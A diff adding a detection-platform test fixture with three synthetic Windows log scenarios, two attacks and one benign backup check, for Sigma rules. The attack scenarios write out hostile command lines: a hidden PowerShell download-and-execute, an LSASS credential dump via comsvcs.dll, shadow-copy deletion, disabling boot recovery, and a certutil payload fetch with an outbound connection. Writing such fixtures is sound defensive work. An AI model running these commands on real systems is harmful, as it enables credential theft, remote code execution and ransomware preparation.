@@ -1,0 +1,43 @@
+schema: incident-test/v1
+description: >-
+  Three pieces of work the platform must tell apart. Each is a few vendor-shaped log events of one machine, sent through
+  the intake; nothing runs on any host. The names are drawn for each run. `alert` is the detection the events are proven
+  to raise (`make check-incident-test` runs them through the gateway VRL and the Sigma rules), and `want` is what the case
+  must end as: TP for an attack, none for work that must open no case.
+scenarios:
+  - id: ransomware-prep
+    name: A document opens a shell, credentials are dumped, the shadow copies are deleted
+    host: "FIN-WS-{{N}}"
+    user: "{{USER}}"
+    want: TP
+    alert: SIGMA_REALTIME_ANTI_RECOVERY
+    steps:
+      - {at: 0, parent: WINWORD.EXE, image: '\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', cmd: 'powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.47/u.ps1'')"'}
+      - {at: 40, parent: powershell.exe, image: '\Windows\System32\whoami.exe', cmd: 'whoami.exe /all'}
+      - {at: 65, parent: powershell.exe, image: '\Windows\System32\net.exe', cmd: 'net.exe group "Domain Admins" /domain'}
+      - {at: 130, parent: powershell.exe, image: '\Windows\System32\rundll32.exe', cmd: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Windows\Temp\d.bin full'}
+      - {at: 210, parent: cmd.exe, image: '\Windows\System32\vssadmin.exe', cmd: 'vssadmin.exe delete shadows /all /quiet'}
+      - {at: 218, parent: cmd.exe, image: '\Windows\System32\bcdedit.exe', cmd: 'bcdedit.exe /set {default} recoveryenabled no'}
+
+  - id: database-shell
+    name: A database server runs a shell, looks around and fetches a program
+    host: "SQL-PRD-{{N}}"
+    user: "svc_mssql"
+    want: TP
+    alert: SIGMA_REALTIME_DATABASE_SPAWNS_SHELL_WINDOWS
+    steps:
+      - {at: 0, parent: sqlservr.exe, image: '\Windows\System32\cmd.exe', cmd: 'cmd.exe /c whoami /priv'}
+      - {at: 35, parent: sqlservr.exe, image: '\Windows\System32\cmd.exe', cmd: 'cmd.exe /c net user /domain'}
+      - {at: 90, parent: cmd.exe, image: '\Windows\System32\certutil.exe', cmd: 'certutil.exe -urlcache -split -f http://203.0.113.86/s.exe C:\Users\Public\s.exe'}
+      - {at: 120, parent: cmd.exe, image: '\Users\Public\s.exe', cmd: 'C:\Users\Public\s.exe -connect 203.0.113.86:443'}
+
+  - id: backup-check
+    name: An administrator reads the state of the backups and restarts a service
+    host: "BKP-SRV-{{N}}"
+    user: "adm.{{USER}}"
+    want: none
+    steps:
+      - {at: 0, parent: cmd.exe, image: '\Windows\System32\vssadmin.exe', cmd: 'vssadmin.exe list shadows'}
+      - {at: 45, parent: cmd.exe, image: '\Windows\System32\wbadmin.exe', cmd: 'wbadmin.exe get versions'}
+      - {at: 100, parent: cmd.exe, image: '\Windows\System32\sc.exe', cmd: 'sc.exe query VSS'}
+      - {at: 140, parent: cmd.exe, image: '\Windows\System32\Robocopy.exe', cmd: 'robocopy D:\Backup E:\Archive /E /LOG:D:\Logs\archive.log'}
